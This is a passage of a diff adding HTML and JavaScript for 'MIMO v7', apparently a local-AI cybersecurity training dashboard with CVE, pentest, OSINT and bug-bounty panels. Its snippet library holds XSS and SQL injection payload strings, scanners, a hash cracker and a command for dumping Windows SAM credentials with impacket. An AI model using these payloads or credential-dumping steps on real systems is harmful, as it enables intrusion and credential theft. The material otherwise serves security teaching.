+          <div class="sbtt">System</div>
+          <div class="met-g">
+            <div class="met"><div class="met-l">CPU</div><div class="met-v" style="color:var(--g)" id="mcpu">--</div><div class="met-bar"><div class="met-fill" id="mcpub" style="width:0%;background:linear-gradient(90deg,var(--g),var(--c))"></div></div></div>
+            <div class="met"><div class="met-l">RAM</div><div class="met-v" style="color:var(--o)" id="mram">--</div><div class="met-bar"><div class="met-fill" id="mramb" style="width:0%;background:linear-gradient(90deg,var(--o),var(--g))"></div></div></div>
+            <div class="met"><div class="met-l">Threats</div><div class="met-v" style="color:var(--r)" id="mthr">0</div></div>
+            <div class="met"><div class="met-l">AI Model</div><div class="met-v" style="color:var(--c);font-size:.6rem" id="mmdl">phi3</div></div>
+          </div>
+        </div>
+        <div class="sblk">
+          <div class="sbtt">XP · <span style="color:var(--g)" id="xplbl">Lv1 · 0 XP</span></div>
+          <div class="xpbar"><div class="xpfill" id="xpfill" style="width:0%"></div></div>
+        </div>
+        <div class="sblk">
+          <div class="sbtt">Security Tip</div>
+          <div class="tipbox"><div style="font-family:'JetBrains Mono';font-size:.48rem;color:var(--c);letter-spacing:.1em;margin-bottom:4px">◈ TIP</div><div id="tip" style="font-size:.72rem;line-height:1.58">Loading…</div></div>
+        </div>
+        <div class="sblk">
+          <div class="sbtt">Network</div>
+          <div style="font-family:'JetBrains Mono';font-size:.56rem;color:var(--g)" id="netip">--</div>
+          <div style="font-family:'JetBrains Mono';font-size:.5rem;color:var(--dim);cursor:pointer;margin-top:2px;word-break:break-all" id="shareurl" onclick="copyShare()">Share: --</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- CODESPACE -->
+    <div class="pane" id="pc">
+      <div class="ctbar">
+        <span style="font-family:'JetBrains Mono';font-size:.5rem;color:var(--dim)">LANG:</span>
+        <div id="lbtns" style="display:flex;gap:3px;flex-wrap:wrap"></div>
+        <div style="margin-left:auto;display:flex;gap:5px;align-items:center">
+          <span style="font-family:'JetBrains Mono';font-size:.5rem;color:var(--dim)" id="cpos">Ln 1 Col 1</span>
+        </div>
+      </div>
+      <div class="cmain">
+        <div class="snipanel">
+          <div class="snipcat">Security Snippets</div>
+          <div id="snips"></div>
+          <div class="snipcat">Libraries</div>
+          <div id="libs" style="font-family:'JetBrains Mono';font-size:.5rem;color:var(--dim);line-height:1.75;padding:3px 7px"></div>
+          <div class="snipcat">Templates</div>
+          <div class="snipit" onclick="loadTpl('http')">HTTP Request</div>
+          <div class="snipit" onclick="loadTpl('socket')">Socket Client</div>
+          <div class="snipit" onclick="loadTpl('regex')">Regex Extract</div>
+          <div class="snipit" onclick="loadTpl('encode')">Base64/Hex Encode</div>
+        </div>
+        <div class="edwrap">
+          <div class="guttr" id="gutter">1</div>
+          <textarea id="CE" spellcheck="false" placeholder="// Select a language above and start coding
+// MIMO will run, analyze, and explain your code via WSL2 Kali" oninput="updG()" onkeydown="tabKey(event)" onclick="updC(event)" onkeyup="updC(event)"></textarea>
+        </div>
+      </div>
+      <div class="cact">
+        <button class="btn" onclick="runCode()">▶ RUN (WSL2 Kali)</button>
+        <button class="btn c" onclick="aiSecReview()">🔍 Security Review</button>
+        <button class="btn p" onclick="aiExplain()">💬 Explain</button>
+        <button class="btn o" onclick="aiImprove()">⚡ Optimize</button>
+        <button class="btn" onclick="aiDebug()">🐛 Debug</button>
+        <button class="btn r" style="margin-left:auto" onclick="document.getElementById('CE').value='';updG()">✕ Clear</button>
+        <button class="btn" onclick="navigator.clipboard.writeText(document.getElementById('CE').value)">📋 Copy</button>
+        <button class="btn" onclick="dlCode()">⬇ Save</button>
+      </div>
+      <div class="outpanel">
+        <div class="otabs">
+          <div class="otab on" onclick="swOut('run',this)">▶ Output</div>
+          <div class="otab" onclick="swOut('ai',this)">🤖 AI Analysis</div>
+          <div class="otab" onclick="swOut('libs',this)">📦 Libraries</div>
+        </div>
+        <div class="ocont" id="orun">// Run your code to see output</div>
+        <div class="ocont ai" id="oai" style="display:none">// Click Security Review or Explain for AI analysis</div>
+        <div class="ocont" id="olibs" style="display:none">// Select a language to see available libraries</div>
+      </div>
+    </div>
+
+    <!-- CVE DB -->
+    <div class="pane" id="pcve">
+      <div class="cveleft">
+        <div class="sec-h"><div class="sh-t">🔴 CVE DATABASE</div><div class="sh-s" style="margin-left:auto">NVD Real-time</div></div>
+        <div class="cvesrch">
+          <div class="row"><input class="inp" id="cveq" placeholder="Search: apache, log4j, windows, openssh…" onkeydown="if(event.key==='Enter')srchCVE()"><button class="btn" onclick="srchCVE()">🔍</button></div>
+          <div class="row" style="flex-wrap:wrap;gap:3px">
+            <button class="btn c" style="font-size:.5rem;padding:2px 7px" onclick="qCVE('CVE-2021-44228')">Log4Shell</button>
+            <button class="btn r" style="font-size:.5rem;padding:2px 7px" onclick="qCVE('CVE-2017-0144')">EternalBlue</button>
+            <button class="btn o" style="font-size:.5rem;padding:2px 7px" onclick="qCVE('CVE-2024-3400')">PAN-OS RCE</button>
+            <button class="btn" style="font-size:.5rem;padding:2px 7px" onclick="qCVE('CVE-2022-30190')">Follina</button>
+            <button class="btn p" style="font-size:.5rem;padding:2px 7px" onclick="recentCVEs()">📡 Recent High+</button>
+          </div>
+        </div>
+        <div class="cvelist" id="cvelist"><div style="padding:20px;text-align:center;font-family:'JetBrains Mono';font-size:.6rem;color:var(--dim)">Search or select a quick CVE</div></div>
+      </div>
+      <div class="cveright">
+        <div class="sec-h" id="cvehd"><div class="sh-t" id="cveid-lbl">Select a CVE</div><div id="cvescore" style="margin-left:auto;font-family:'Orbitron';font-size:1.35rem;font-weight:900;color:var(--g)">--</div></div>
+        <div class="cvedetail md" id="cvedetail"><div style="padding:40px;text-align:center;font-family:'JetBrains Mono';font-size:.62rem;color:var(--dim)">Select a CVE to view CVSS breakdown, exploit analysis, detection rules, and patch guide</div></div>
+      </div>
+    </div>
+
+    <!-- PENTEST MENTOR -->
+    <div class="pane" id="ppentest">
+      <div class="ptlayout">
+        <div class="ptleft">
+          <div class="sec-h"><div class="sh-t">💀 PENTEST</div><div class="sh-s" style="margin-left:6px">AI Mentor</div></div>
+          <div class="pttools" id="ptlist"></div>
+        </div>
+        <div class="ptmain" id="ptmain"></div>
+      </div>
+    </div>
+
+    <!-- OSINT -->
+    <div class="pane" id="posint">
+      <div class="ptlayout">
+        <div class="ptleft">
+          <div class="sec-h"><div class="sh-t">🔍 OSINT</div></div>
+          <div class="pttools" id="osintlist"></div>
+        </div>
+        <div class="ptmain" id="osintmain"></div>
+      </div>
+    </div>
+
+    <!-- MISSIONS -->
+    <div class="pane" id="psc">
+      <div class="scleft" id="sclist"></div>
+      <div class="scmain" id="scmain">
+        <div style="flex:1;display:flex;align-items:center;justify-content:center;text-align:center;font-family:'JetBrains Mono';font-size:.64rem;color:var(--dim);padding:30px;line-height:2">
+          🎯 Select a mission to begin<br>CTF puzzles · Corporate breach simulations<br>Forensics · IoT hacking · Web app hunting<br><br>MIMO acts as your live mentor throughout
+        </div>
+      </div>
+    </div>
+
+    <!-- NEWS -->
+    <div class="pane" id="pnews">
+      <div class="ncats">
+        <div class="sec-h" style="padding:7px 6px;margin-bottom:5px"><div class="sh-t" style="font-size:.6rem">📡 FEEDS</div></div>
+        <div class="ncatb on" onclick="nFilter('all',this)">🌐 All</div>
+        <div class="ncatb" onclick="nFilter('reddit',this)">🟠 r/netsec</div>
+        <div class="ncatb" onclick="nFilter('hn',this)">⬛ HackerNews</div>
+        <div class="ncatb" onclick="nFilter('threat-intel',this)">🧠 Threat Intel</div>
+        <div class="ncatb" onclick="nFilter('vulns',this)">🔴 Vulns</div>
+        <div class="ncatb" onclick="nFilter('breaches',this)">💥 Breaches</div>
+        <div class="ncatb" onclick="nFilter('exploits',this)">💉 Exploits</div>
+        <div class="ncatb" onclick="nFilter('tech',this)">⚙ Tech</div>
+      </div>
+      <div class="nright">
+        <div class="nbar">
+          <span style="font-family:'JetBrains Mono';font-size:.54rem;color:var(--dim)">r/netsec · HackerNews · Krebs · Dark Reading · Threatpost · Bleeping Computer · THN</span>
+          <button class="btn c" style="margin-left:auto;font-size:.52rem;padding:3px 9px" onclick="loadNews(true)">🔄 Refresh</button>
+          <button class="btn" style="font-size:.52rem;padding:3px 9px" onclick="aiNewsSum()">🤖 AI Summary</button>
+        </div>
+        <div class="ngrid" id="ngrid"><div style="padding:40px;text-align:center;font-family:'JetBrains Mono';font-size:.62rem;color:var(--dim)">📡 Loading…</div></div>
+      </div>
+    </div>
+
+    <!-- THREATS -->
+    <div class="pane" id="pthr">
+      <div class="sec-h">
+        <div class="sh-t">⚠ THREAT MONITOR</div>
+        <div class="sh-s" style="margin-left:8px">Last: <span id="tls">never</span> · <span id="thosts">0</span> hosts · <span id="tthr" style="color:var(--r)">0</span> active</div>
+        <button class="btn r" style="margin-left:auto" onclick="doScan()">▶ SCAN NOW</button>
+        <button class="btn c" style="margin-left:6px" onclick="analyzeThreats()">🤖 Analyze+Exploits</button>
+      </div>
+      <div style="flex:1;overflow-y:auto;padding:9px 11px;display:flex;flex-direction:column;gap:4px;scrollbar-width:thin;scrollbar-color:var(--dim) transparent;" id="thrlist">
+        <div style="padding:30px;text-align:center;font-family:'JetBrains Mono';font-size:.6rem;color:var(--dim)">🔍 Click SCAN NOW</div>
+      </div>
+      <div id="exprecs" style="border-top:1px solid var(--bd);padding:9px 11px;max-height:210px;overflow-y:auto;display:none;flex-direction:column;gap:5px;scrollbar-width:thin;"></div>
+    </div>
+
+    <!-- MAP -->
+    <div class="pane" id="pmap">
+      <div class="sec-h"><div class="sh-t">🌍 GLOBAL THREAT MAP</div></div>
+      <div class="mapwrap">
+        <canvas id="mapC"></canvas>
+        <div class="mapov">
+          <input class="inp" id="mapip" placeholder="IP to locate…" style="max-width:190px">
+          <button class="btn" onclick="plotIP()">📍 Locate</button>
+          <button class="btn r" onclick="plotThreats()">🔴 Threats</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- BUG BOUNTY -->
+    <div class="pane" id="pbb">
+      <div class="sec-h"><div class="sh-t">💰 BUG BOUNTY PLATFORM</div></div>
+      <div class="bbtabs">
+        <div class="bbt on" onclick="bbTab('programs',this)">📋 Programs</div>
+        <div class="bbt" onclick="bbTab('recon',this)">🔍 Recon</div>
+        <div class="bbt" onclick="bbTab('templates',this)">📄 Templates</div>
+        <div class="bbt" onclick="bbTab('aireport',this)">🤖 AI Report</div>
+        <div class="bbt" onclick="bbTab('payouts',this)">💵 Payouts</div>
+      </div>
+      <div class="bbbody" id="bbbody">
+        <div id="bb-programs"></div>
+        <div id="bb-recon" style="display:none;flex-direction:column;gap:6px">
+          <div class="row"><input class="inp" id="bbdom" placeholder="Target domain"><button class="btn" onclick="bbRecon()">🔍 Recon</button></div>
+          <div id="bbreconout"></div>
+        </div>
+        <div id="bb-templates" style="display:none;flex-direction:column;gap:6px">
+          <div id="tmplbtns" style="display:flex;flex-wrap:wrap;gap:4px"></div>
+          <div class="row"><input class="inp" id="tmplep" placeholder="Endpoint (e.g. /api/login)"><input class="inp" id="tmplpar" placeholder="Parameter"></div>
+          <input class="inp" id="tmplurl" placeholder="Full URL">
+          <button class="btn" onclick="fillTmpl()">🤖 Generate Report</button>
+          <pre id="tmplout" style="display:none;padding:9px;background:rgba(0,0,0,.35);border:1px solid var(--bd);border-radius:3px;font-size:.62rem;white-space:pre-wrap;max-height:280px;overflow-y:auto"></pre>
+        </div>
+        <div id="bb-aireport" style="display:none;flex-direction:column;gap:6px">
+          <div class="row"><input class="inp" id="rtgt" placeholder="Target / Program"><select class="sel" id="rsev"><option>Critical</option><option>High</option><option>Medium</option><option>Low</option></select></div>
+          <input class="inp" id="rttl" placeholder="Vulnerability title">
+          <textarea class="inp" id="rdesc" rows="3" placeholder="Description + Steps to Reproduce + Impact" style="resize:vertical;line-height:1.5"></textarea>
+          <input class="inp" id="rpoc" placeholder="PoC payload">
+          <button class="btn" onclick="writeReport()">🤖 Write Full Report</button>
+          <pre id="rptout" style="display:none;padding:9px;background:rgba(0,0,0,.35);border:1px solid var(--bd);border-radius:3px;font-size:.62rem;white-space:pre-wrap;max-height:320px;overflow-y:auto"></pre>
+        </div>
+        <div id="bb-payouts" style="display:none;flex-direction:column;gap:6px">
+          <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:6px;margin-bottom:3px">
+            <div class="met"><div class="met-l">Earned</div><div class="met-v" style="color:var(--g)" id="pytot">$0</div></div>
+            <div class="met"><div class="met-l">Pending</div><div class="met-v" style="color:var(--o)" id="pypend">$0</div></div>
+            <div class="met"><div class="met-l">Reports</div><div class="met-v" style="color:var(--c)" id="pycnt">0</div></div>
+          </div>
+          <div class="row" style="flex-wrap:wrap;gap:4px">
+            <input class="inp" id="pyprog" placeholder="Program" style="min-width:110px">
+            <input class="inp" id="pyttl" placeholder="Vuln title" style="flex:2">
+            <select class="sel" id="pysev"><option>Critical</option><option>High</option><option>Medium</option><option>Low</option></select>
+            <input class="inp" id="pyamt" type="number" placeholder="$" style="width:68px">
+            <select class="sel" id="pyst"><option value="submitted">Submitted</option><option value="triaged">Triaged</option><option value="pending">Pending</option><option value="paid">Paid ✓</option><option value="duplicate">Dup</option></select>
+            <button class="btn" onclick="addPayout()">+ Add</button>
+          </div>
+          <div id="pylist"></div>
+        </div>
+      </div>
+    </div>
+  </div><!-- /panels -->
+
+  <div class="xppop" id="xppop"></div>
+
+  <div class="sbar">
+    <span>MIMO v7.0</span><div class="sbar-sep"></div><span>LOCAL AI</span><div class="sbar-sep"></div>
+    <span id="sbip">--</span><div class="sbar-sep"></div><span id="sbclk">--:--:--</span>
+    <div style="margin-left:auto;display:flex;gap:4px">
+      <span class="scap" style="border-color:rgba(255,48,96,.28);color:var(--r)">CVE-DB</span>
+      <span class="scap" style="border-color:rgba(0,255,179,.22);color:var(--g)">LOCAL-AI</span>
+      <span class="scap" style="border-color:rgba(0,212,255,.22);color:var(--c)">OSINT</span>
+      <span class="scap" style="border-color:rgba(255,215,0,.22);color:var(--gold)">BOUNTY</span>
+      <span class="scap" style="border-color:rgba(184,77,255,.22);color:var(--pur)">MISSIONS</span>
+    </div>
+  </div>
+</div>
+<script>
+window.onerror=function(msg,src,line,col,err){
+  var d=document.createElement('div');
+  d.style.cssText='position:fixed;bottom:0;left:0;right:0;background:#1a0000;color:#ff3060;font-family:monospace;font-size:11px;padding:8px 12px;z-index:99999;border-top:1px solid #ff3060';
+  d.textContent='JS ERROR: '+msg+' (line '+line+')';
+  document.body.appendChild(d);
+  return false;
+};
+// ═══════════════════ CONFIG ═══════════════════
+const B='http://localhost:8000', E='http://localhost:8001';
+let CU='operator',sid='mimo-'+Math.random().toString(36).slice(2,9);
+let ws=null,aiEl=null,aiTxt='',voiceOn=false,fVoice=null;
+let thrData=[],mapPins=[],mapInit=false,xpTotal=0;
+let scStates={},activeScen=null,allNews=[],newsFilt='all';
+let curLang='python',bbPayouts=JSON.parse(localStorage.getItem('mbbp')||'[]');
+let tmplSel='sqli', cveCache=[];
+
+// ═══════════════════ INIT (no auth) ═══════════════════
+function getId(id){return document.getElementById(id);}
+function initApp(){
+  getId('uname').textContent=CU;getId('uav').textContent=CU[0].toUpperCase();
+  connectWS();loadHealth();loadTip();startMetrics();startClock();initVoice();
+  renderPT();renderOsint();renderScenarios();buildLangBtns();loadSnips();loadProgs();loadPayoutsUI();loadTmplBtns();
+  setTimeout(()=>loadNews(false),1800);setTimeout(doScan,4000);
+}
+window.addEventListener('DOMContentLoaded',function(){
+  initApp();
+  setTimeout(function(){
+    addMsg('mimo','MIMO v7 online. 🛡️\n\nAll systems operational. Pick a panel or ask me anything!');
+  },500);
+});
+
+// ═══════════════════ WS + HEALTH ══════════════
+function connectWS(){try{ws=new WebSocket(`ws://localhost:8000/ws/${sid}`);ws.onopen=()=>setConn(true);ws.onmessage=e=>{const d=JSON.parse(e.data);if(d.type==='chunk')appendCk(d.content);if(d.type==='done')doneAI(d.model);};ws.onerror=ws.onclose=()=>{setConn(false);setTimeout(connectWS,5000);};}catch{setConn(false);}}
+function setConn(ok){const b=getId('cbadge');b.className='cbadge '+(ok?'cok':'cfail');b.textContent=ok?'✓ Online':'⚠ Offline';getId('d-ai').className='dot '+(ok?'dg':'dr');}
+async function loadHealth(){try{const r=await fetch(`${B}/health`),d=await r.json();setConn(true);if(d.model)getId('mmdl').textContent=d.model.split(':')[0];if(d.network_ip){getId('netip').textContent=d.network_ip;getId('sbip').textContent=d.network_ip;getId('shareurl').textContent=`Share: http://${d.network_ip}:8000/ui`;}if(d.threats)updThrBadge(d.threats);try{await fetch(`${E}/code/languages`);getId('d-ext').className='dot dg';}catch{}}catch{setConn(false);}}
+function copyShare(){navigator.clipboard.writeText(getId('shareurl').textContent.replace('Share: ',''));}
+
+// ═══════════════════ NAV ══════════════════════
+function nav(id,el){document.querySelectorAll('.pane').forEach(p=>p.classList.remove('on'));document.querySelectorAll('.nb').forEach(b=>b.classList.remove('on'));const pid={home:'ph',code:'pc',cve:'pcve',pentest:'ppentest',osint:'posint',sc:'psc',news:'pnews',thr:'pthr',map:'pmap',bb:'pbb'}[id]||'ph';getId(pid)?.classList.add('on');el?.classList.add('on');if(id==='map')initMap();if(id==='thr')loadThreats();if(id==='news'&&!allNews.length)loadNews(false);}
+
+// ═══════════════════ CHAT ═════════════════════
+async function sendChat(){const i=getId('cti'),m=i.value.trim();if(!m)return;i.value='';const mod=getId('cmod').value;addMsg('user',m);showTyp();if(ws&&ws.readyState===1)ws.send(JSON.stringify({message:m,module:mod}));else await streamC(m,mod);}
+async function streamC(m,mod){try{const r=await fetch(`${B}/chat/stream`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({message:m,session_id:sid,module:mod})});const rd=r.body.getReader(),dc=new TextDecoder();while(true){const{done,value}=await rd.read();if(done)break;for(const l of dc.decode(value).split('\n')){if(!l.startsWith('data: '))continue;try{const d=JSON.parse(l.slice(6));if(d.chunk)appendCk(d.chunk);if(d.done)doneAI(d.model);}catch{}}}}catch{removeTyp();addMsg('mimo','⚠ Backend offline. Run START_MIMO.bat to start the server.');}}
+function appendCk(ch){removeTyp();if(!aiEl){const w=document.createElement('div');w.className='msg';w.innerHTML=`<div class="bav m">M</div><div><div class="bub m md" id="aib"></div><div class="mtime">MIMO · now</div></div>`;getId('msgs').appendChild(w);aiEl=getId('aib');scM();}aiTxt+=ch;aiEl.innerHTML=rMd(aiTxt);scM();}
+function doneAI(model){const t=aiTxt;aiEl=null;removeTyp();if(model)getId('mmdl').textContent=model.split(':')[0];if(voiceOn&&t)mimoSpeak(t.replace(/[#*`>]/g,'').split(/[.!?]\s+/).slice(0,2).join('. '));}
+function addMsg(who,txt){removeTyp();const t=new Date().toTimeString().slice(0,5);const d=document.createElement('div');d.className='msg'+(who==='user'?' u':'');d.innerHTML=who==='user'?`<div class="bav u">${CU[0].toUpperCase()}</div><div><div class="bub u">${txt}</div><div class="mtime" style="text-align:right">You · ${t}</div></div>`:`<div class="bav m">M</div><div><div class="bub m md">${rMd(txt)}</div><div class="mtime">MIMO · ${t}</div></div>`;getId('msgs').appendChild(d);scM();}
+let typEl=null;
+function showTyp(){if(typEl)return;typEl=document.createElement('div');typEl.className='msg';typEl.innerHTML='<div class="bav m">M</div><div><div class="bub m"><div class="typ"><span></span><span></span><span></span></div></div></div>';getId('msgs').appendChild(typEl);scM();}
+function removeTyp(){if(typEl){typEl.remove();typEl=null;}}
+function scM(){const c=getId('msgs');c.scrollTop=c.scrollHeight;}
+function rMd(t){return t.replace(/```(\w*)\n?([\s\S]*?)```/g,'<pre><code>$2</code></pre>').replace(/`([^`]+)`/g,'<code>$1</code>').replace(/\*\*(.*?)\*\*/g,'<strong>$1</strong>').replace(/^## (.+)$/gm,'<h2>$1</h2>').replace(/^### (.+)$/gm,'<h3>$1</h3>').replace(/\n/g,'<br>');}
+async function aiOnce(msg,mod='general'){try{const r=await fetch(`${B}/chat/stream`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({message:msg,session_id:sid,module:mod})});const rd=r.body.getReader(),dc=new TextDecoder();let txt='';while(true){const{done,value}=await rd.read();if(done)break;for(const l of dc.decode(value).split('\n')){if(!l.startsWith('data: '))continue;try{const d=JSON.parse(l.slice(6));if(d.chunk)txt+=d.chunk;}catch{}}}return txt;}catch{return 'Backend offline.';}}
+
+// ═══════════════════ VOICE (FEMALE) ══════════════
+function initVoice(){if(!('speechSynthesis'in window))return;const load=()=>{const vs=speechSynthesis.getVoices();const pref=['Samantha','Microsoft Zira Desktop','Google UK English Female','Karen','Moira','Tessa','Fiona','Victoria','Allison','Ava'];for(const n of pref){fVoice=vs.find(v=>v.name.includes(n));if(fVoice)break;}if(!fVoice)fVoice=vs.find(v=>v.lang.startsWith('en'));};if(speechSynthesis.getVoices().length)load();speechSynthesis.onvoiceschanged=load;}
+function mimoSpeak(txt){if(!voiceOn||!window.speechSynthesis)return;speechSynthesis.cancel();const u=new SpeechSynthesisUtterance(txt.slice(0,480));if(fVoice)u.voice=fVoice;u.rate=0.9;u.pitch=1.12;u.volume=0.92;const b=getId('vbtn');u.onstart=()=>b?.classList.add('spk');u.onend=()=>b?.classList.remove('spk');speechSynthesis.speak(u);}
+function toggleVoice(){voiceOn=!voiceOn;getId('vst').textContent=voiceOn?'ON':'OFF';if(voiceOn){initVoice();mimoSpeak('Voice mode active. I will speak responses.');}else speechSynthesis?.cancel();}
+let recog=null,lstn=false;
+if('webkitSpeechRecognition'in window||'SpeechRecognition'in window){const SR=window.SpeechRecognition||window.webkitSpeechRecognition;recog=new SR();recog.onresult=e=>{getId('cti').value=e.results[0][0].transcript;stopMic();sendChat();};recog.onerror=recog.onend=stopMic;}
+function toggleMic(){lstn?stopMic():startMic();}
+function startMic(){if(!recog)return;lstn=true;getId('micb').classList.add('lst');getId('micb').textContent='🔴';try{recog.start();}catch{}}
+function stopMic(){lstn=false;getId('micb').classList.remove('lst');getId('micb').textContent='🎤';try{recog.stop();}catch{}}
+
+// ═══════════════════ CODESPACE ════════════════
+const LANGS={python:{icon:"🐍",libs:"hashlib, socket, requests, scapy, cryptography, paramiko, pwntools, struct, re, os, sys, subprocess, base64"},javascript:{icon:"⚡",libs:"crypto, net, fs, axios, ws, puppeteer, node-fetch, cheerio"},bash:{icon:"🐧",libs:"nmap, curl, wget, netcat, openssl, awk, sed, grep, jq, hydra"},powershell:{icon:"🔵",libs:"Net.WebClient, System.Net, Invoke-WebRequest, SecureString, ADSI"},c:{icon:"⚙",libs:"stdio.h, stdlib.h, string.h, sys/socket.h, netinet/in.h, openssl/ssl.h"},cpp:{icon:"⚙",libs:"iostream, string, vector, socket, openssl, boost"},rust:{icon:"🦀",libs:"std::net, tokio, reqwest, serde, regex"},go:{icon:"🐹",libs:"net, crypto, os, bufio, encoding/json, net/http"},ruby:{icon:"💎",libs:"net/http, openssl, base64, digest, socket"},php:{icon:"🐘",libs:"curl, socket, openssl, pcre, json"},sql:{icon:"🗄",libs:"sqlite3 :memory:"},lua:{icon:"🌙",libs:"socket, io, os, string"}};
+const SNIPPETS=(function(){
+const py_port="import socket\nfor p in [21,22,23,80,443,445,3306,3389,6379,8080,8443]:\n    s=socket.socket()\n    s.settimeout(.5)\n    if s.connect_ex((\"127.0.0.1\",p))==0: print(f\"[+] {p}/tcp OPEN\")\n    s.close()";
+const py_hash="import hashlib\ntarget=\"5f4dcc3b5aa765d61d8327deb882cf99\" # MD5 of \"password\"\nfor w in [\"password\",\"123456\",\"admin\",\"letmein\",\"qwerty\",\"dragon\"]:\n    if hashlib.md5(w.encode()).hexdigest()==target: print(f\"[+] Cracked: {w}\"); break";
+const py_xss="payloads=[\"<script>alert(1)<\\/script>\",\"<img src=x onerror=alert(1)>\",\"<svg onload=alert(1)>\"]\nfor p in payloads: print(p)";
+const py_jwt="import base64,json\ntok=\"eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJ1c2VyIn0.xyz\"\nfor p in tok.split(\".\")[:2]:\n    pad=p+\"=\"*(4-len(p)%4)\n    try: print(json.loads(base64.urlsafe_b64decode(pad)))\n    except: pass";
+const py_sqli="import urllib.parse\npayloads=[\"' OR '1'='1\",\"' OR 1=1--\",\"1; SELECT version()--\",\"' UNION SELECT null,user(),version()--\"]\nfor p in payloads:\n    print(f\"Payload: {urllib.parse.quote(p)}\")";
+const bash_dir="for e in admin login wp-admin .env config backup .git phpmyadmin api v1 v2; do\n  c=$(curl -s -o /dev/null -w \"%{http_code}\" http://${1:-target.com}/$e)\n  [ \"$c\" != \"404\" ] && [ \"$c\" != \"000\" ] && echo \"[$c] /$e\"\ndone";
+const bash_sub="for s in www mail ftp admin api vpn dev staging beta test git jenkins; do\n  r=$(dig +short $s.${1:-example.com} 2>/dev/null)\n  [ -n \"$r\" ] && echo \"[+] $s.${1:-example.com} \u2192 $r\"\ndone";
+const bash_log="grep 'Failed password' /var/log/auth.log 2>/dev/null | awk '{print $11}' | sort | uniq -c | sort -rn | head -20";
+const ps_net="# Scan local subnet\n$subnet=\"192.168.1\"\n1..254 | ForEach-Object {\n  $ip=\"$subnet.$_\"\n  if(Test-Connection -ComputerName $ip -Count 1 -Quiet -TimeoutSeconds 1){\n    Write-Host \"[+] $ip ALIVE\"\n  }\n}";
+const ps_hash="# Get NTLM hashes (requires admin)\n$path=\"C:\\\\Windows\\\\System32\\\\config\"\nWrite-Host \"SAM: $path\\\\SAM\"\nWrite-Host \"System: $path\\\\SYSTEM\"\nWrite-Host \"Use: impacket-secretsdump -sam SAM -system SYSTEM LOCAL\"";
+const js_hdr="const https=require('https');\nhttps.get('https://example.com',r=>{\n  const hdr=r.headers;\n  console.log('Status:',r.statusCode);\n  ['server','x-powered-by','x-frame-options','content-security-policy'].forEach(h=>hdr[h]&&console.log(h+':',hdr[h]));\n}).on('error',e=>console.error(e));";
+const js_b64="const s='Hello, hacker!';\nconst enc=Buffer.from(s).toString('base64');\nconst dec=Buffer.from(enc,'base64').toString('utf8');\nconsole.log('Encoded:',enc);\nconsole.log('Decoded:',dec);";
+const c_tcp="#include <stdio.h>\n#include <sys/socket.h>\n#include <netinet/in.h>\n#include <arpa/inet.h>\n#include <unistd.h>\nint main(){\n  int ports[]={22,80,443,445,3306,3389};\n  for(int i=0;i<6;i++){\n    int s=socket(AF_INET,SOCK_STREAM,0);\n    struct sockaddr_in a={.sin_family=AF_INET,.sin_port=htons(ports[i]),.sin_addr.s_addr=inet_addr(\"127.0.0.1\")};\n    struct timeval tv={.tv_sec=1};\n    setsockopt(s,SOL_SOCKET,SO_RCVTIMEO,&tv,sizeof(tv));\n    if(!connect(s,(struct sockaddr*)&a,sizeof(a)))printf(\"[+] %d OPEN\\n\",ports[i]);\n    close(s);\n  }return 0;\n}";
+const rs_scan="use std::net::TcpStream;\nuse std::time::Duration;\nfn main(){\n    let ports=[22u16,80,443,445,3306,3389];\n    for p in ports{\n        if TcpStream::connect_timeout(&format!(\"127.0.0.1:{p}\").parse().unwrap(),Duration::from_millis(500)).is_ok(){\n            println!(\"[+] {p} OPEN\");\n        }\n    }\n}";
+const go_http="package main\nimport(\"fmt\";\"net/http\";\"time\")\nfunc main(){\n  urls:=[]string{\"http://example.com/admin\",\"http://example.com/.env\",\"http://example.com/.git/config\"}\n  client:=&http.Client{Timeout:5*time.Second}\n  for _,u:=range urls{\n    r,e:=client.Get(u)\n    if e==nil{fmt.Printf(\"[%d] %s\\n\",r.StatusCode,u);r.Body.Close()}\n  }\n}";
+return {
+  python:{"Port Scanner":py_port,"Hash Cracker":py_hash,"XSS Payloads":py_xss,"JWT Decoder":py_jwt,"SQLi Tester":py_sqli},
+  bash:{"Dir Brute":bash_dir,"Subdomain Enum":bash_sub,"Log Bruteforce":bash_log},
+  powershell:{"Network Discovery":ps_net,"Get Hashes":ps_hash},
+  javascript:{"HTTP Headers Scan":js_hdr,"Base64 Utils":js_b64},
+  c:{"TCP Connect":c_tcp},
+  rust:{"TCP Scanner":rs_scan},
+  go:{"HTTP Scanner":go_http}
+};})();
+const TPLS=(function(){
+const tpl_http="import requests\n\nr = requests.get('https://example.com', timeout=5)\nprint('Status:', r.status_code)\nprint('Server:', r.headers.get('Server','unknown'))\nprint('Headers:')\nfor k,v in r.headers.items():\n    print(f'  {k}: {v}')";
+const tpl_socket="import socket\n\ndef banner_grab(ip, port):\n    try:\n        s = socket.socket()\n        s.settimeout(2)\n        s.connect((ip, port))\n        s.send(b'HEAD / HTTP/1.0\\r\\n\\r\\n')\n        banner = s.recv(1024).decode('utf-8','ignore')\n        s.close()\n        return banner\n    except: return ''\n\nbanner = banner_grab('127.0.0.1', 80)\nprint(banner[:200])";
+const tpl_regex="import re\n\ntext = 'Contact us: user@example.com or admin@test.org\\nIP: 192.168.1.1, also 10.0.0.1'\nemails = re.findall(r'[\\w.+-]+@[\\w-]+\\.[\\w.]+', text)\nips = re.findall(r'\\b(?:\\d{1,3}\\.){3}\\d{1,3}\\b', text)\nprint('Emails:', emails)\nprint('IPs:', ips)";
+const tpl_encode="import base64, binascii\n\ns = 'Hello, hacker!'\nprint('Original: ', s)\nprint('Base64:   ', base64.b64encode(s.encode()).decode())\nprint('Hex:      ', s.encode().hex())\nprint('URL enc:  ', s.replace(' ','%20'))\nprint('Back:     ', base64.b64decode(base64.b64encode(s.encode())).decode())";
+return {http:tpl_http,socket:tpl_socket,regex:tpl_regex,encode:tpl_encode};
+})();
+function buildLangBtns(){const c=getId('lbtns');c.innerHTML=Object.keys(LANGS).map(l=>`<button class="lbtn2${l===curLang?' on':''}" id="lb-${l}" onclick="swLang('${l}')">${LANGS[l].icon} ${l}</button>`).join('');}
